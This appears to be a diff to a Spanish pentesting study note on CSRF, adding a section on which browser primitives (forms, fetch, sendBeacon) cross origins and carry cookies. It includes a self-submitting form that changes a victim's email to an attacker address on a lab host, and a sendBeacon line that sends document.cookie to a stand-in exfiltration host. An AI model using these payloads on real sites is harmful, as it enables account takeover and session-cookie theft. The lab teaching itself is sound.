@@ -4,8 +4,8 @@ tags:
   - Pentesting/Explotacion
   - CSRF
   - Tipo/Introduccion
-Descripción: "Los navegadores modernos han desactivado el CSRF clásico"
-Fecha de actualización: 2026-06-08
+Descripción: "Las primitivas con las que se construye un payload y qué puede cada una: el formulario autoenviado cruza orígenes, fetch no, y por qué eso decide el ataque"
+Fecha de actualización: 2026-12-17
 Nota previa:
 Nota siguiente: "[[01 - Fundamentos y defensas de CSRF]]"
 Area: "[[CSRF.base|CSRF]]"
@@ -45,6 +45,45 @@ Dos detalles que vas a usar en cada payload:
 
 > [!warning]+ Adjuntar la cookie no garantiza poder leer la respuesta
 > `credentials: 'include'` hace que la cookie viaje, pero la [[02 - Same-Origin Policy y CORS|Same-Origin Policy]] puede impedirte **leer** la respuesta si el destino es otro origen y no hay `CORS` que lo permita. Enviar y leer son dos permisos distintos: un CSRF clásico solo necesita enviar; exfiltrar datos cross-origin necesita además leer.
+
+# La primitiva que sí cruza orígenes: el formulario HTML
+
+<mark style="background: #FF5582A6;">`XMLHttpRequest` y `Fetch` son las primitivas del XSS, no las del CSRF puro</mark>. Una petición cross-origin lanzada desde JavaScript la gobierna CORS: sin una misconfiguración, el navegador la bloquea o la envía sin leer respuesta, y con un `Content-Type` no-simple ni siquiera sale (dispara preflight). La primitiva que de verdad funciona desde el sitio del atacante, sin XSS y sin CORS, es la más antigua: **el formulario HTML autoenviado**.
+
+```html
+<form action="https://target.htb/account/email" method="POST" id="f">
+  <input name="email" value="attacker@evil.htb">
+  <input name="confirm" value="attacker@evil.htb">
+</form>
+<script>document.getElementById('f').submit()</script>
+```
+
+Un formulario no está sujeto a CORS porque es una **navegación**, no una lectura: el navegador envía la petición y pinta la respuesta, pero el atacante nunca la lee. Para un CSRF eso basta — <mark style="background: #ADCCFFA6;">el objetivo es que la acción ocurra, no ver el resultado</mark>.
+
+## El cuadro completo de primitivas
+
+| Primitiva | Método | ¿Cookies cross-site? | ¿Lee la respuesta? | ¿Preflight? |
+| - | - | - | - | - |
+| `<img src>`, `<link>`, `<script src>` | `GET` | Sí (subrecurso: `None` solo) | No | No |
+| Navegación (`location`, `<a>`, `<form method=GET>`) | `GET` | Sí (top-level: `Lax` también) | No | No |
+| `<form method=POST>` autoenviado | `POST` | <mark style="background: #FFB86CA6;">Sí (top-level: `Lax-by-default` en su ventana, `None` siempre)</mark> | No | No |
+| `fetch` / XHR *simple* | `GET`/`POST` | Solo con `credentials` **y** CORS que lo permita | Solo con CORS | No |
+| `fetch` / XHR con cabeceras o `Content-Type` JSON | Cualquiera | Solo con CORS | Solo con CORS | **Sí** |
+| `navigator.sendBeacon` | `POST` | Sí | No (es *fire-and-forget*) | No |
+
+<mark style="background: #8000E1A6;">La columna que decide el ataque es la tercera</mark>: un `<form method=POST>` es top-level, así que juega en la liga de `Lax` y no en la de los subrecursos. Un `fetch` cross-site, por muy `credentials: 'include'` que lleve, es un subrecurso: `SameSite=Lax` le corta la cookie siempre, sin excepción ni ventana de 2 minutos. Por eso el PoC de CSRF canónico es un formulario y no un `fetch`.
+
+Los tres `enctype` que un formulario puede fijar —`application/x-www-form-urlencoded`, `multipart/form-data` y `text/plain`— son exactamente los `Content-Type` que no disparan preflight, y son la base del [[06 - Tokens CSRF débiles y CSRF con JSON#Vía `enctype=text/plain`|CSRF contra APIs JSON]].
+
+## `sendBeacon` para exfiltrar sin perder la carrera
+
+Cuando el payload tiene que exfiltrar justo antes de que la página se descargue —tras un clic que navega, o en `beforeunload`—, `fetch` se cancela a medio vuelo. `sendBeacon` está diseñado para eso: el navegador se compromete a entregar la petición aunque el documento muera.
+
+```javascript
+navigator.sendBeacon('https://exfil.htb/log', JSON.stringify({ t: document.cookie }));
+```
+
+Limitaciones a tener presentes: solo `POST`, no se puede leer la respuesta, el `Content-Type` lo fija el tipo del dato que le pases (un `Blob` permite elegirlo), y hay un límite de tamaño que cada navegador fija por su cuenta. Para volcados grandes, trocear.
 
 # El entorno de desarrollo del exploit
 
